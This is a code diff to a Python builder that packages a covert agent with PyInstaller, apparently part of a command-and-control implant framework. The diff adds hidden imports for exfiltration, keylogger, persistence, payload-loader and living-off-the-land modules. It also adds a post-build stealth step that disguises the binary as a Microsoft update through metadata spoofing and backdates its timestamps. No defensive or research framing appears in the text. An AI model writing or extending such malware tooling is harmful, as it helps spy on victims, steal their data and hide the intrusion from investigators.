@@ -22,6 +22,7 @@ except ImportError:
     print("[!] PyInstaller not installed: pip install pyinstaller")
 
 from builder.obfuscator import obfuscate_agent_code, RUNTIME_CHECKS
+from builder.metadata_spoofing import MetadataSpoofing, Timestomping
 
 
 class AgentBuilder:
@@ -168,6 +169,22 @@ sys.modules['config'] = _config_mod
             'cryptography',
             'PIL',
             'pynput',
+            # Agent modules (ensure they're included)
+            'agent.registration',
+            'agent.exfiltration',
+            'agent.tasking',
+            'agent.payload_loader',
+            'agent.lolbins',
+            'agent.obfuscation',
+            'agent.persistence',
+            'agent.self_update',
+            'agent.modules.screenshot',
+            'agent.modules.keylogger',
+            # Common modules
+            'common.config',
+            'common.utils',
+            'common.crypto',
+            'common.sheet_manager',
         ]
         for module in hidden_imports:
             pyinstaller_args.append(f'--hidden-import={module}')
@@ -227,6 +244,9 @@ sys.modules['config'] = _config_mod
         with open(metadata_file, 'w') as f:
             json.dump(build_info, f, indent=2)
 
+        # Post-build processing
+        self._post_build_processing(output_file, platform)
+
         print(f"\n{'='*60}")
         print(f"✅ BUILD SUCCESSFUL")
         print(f"{'='*60}")
@@ -237,6 +257,28 @@ sys.modules['config'] = _config_mod
         print(f"{'='*60}\n")
 
         return build_info
+
+    def _post_build_processing(self, output_file: Path, platform: str):
+        """Apply post-build stealth techniques"""
+        try:
+            # Apply metadata spoofing
+            metadata_template = self.config.get('metadata_template', 'microsoft_update')
+            if metadata_template:
+                print(f"[*] Applying metadata spoofing: {metadata_template}")
+                spoofer = MetadataSpoofing()
+                spoofer.apply_metadata(str(output_file), template=metadata_template)
+
+            # Apply timestomping
+            if self.config.get('timestomp', True):
+                print(f"[*] Applying timestomping...")
+                if platform == 'windows':
+                    Timestomping.match_windows_install(str(output_file))
+                else:
+                    Timestomping.stomp_old(str(output_file), days_old=365)
+
+        except Exception as e:
+            print(f"[!] Post-build processing warning: {e}")
+            print(f"[*] Binary is still usable")
 
     def build_all_platforms(self) -> list:
         """Build for Windows, Linux, and macOS"""
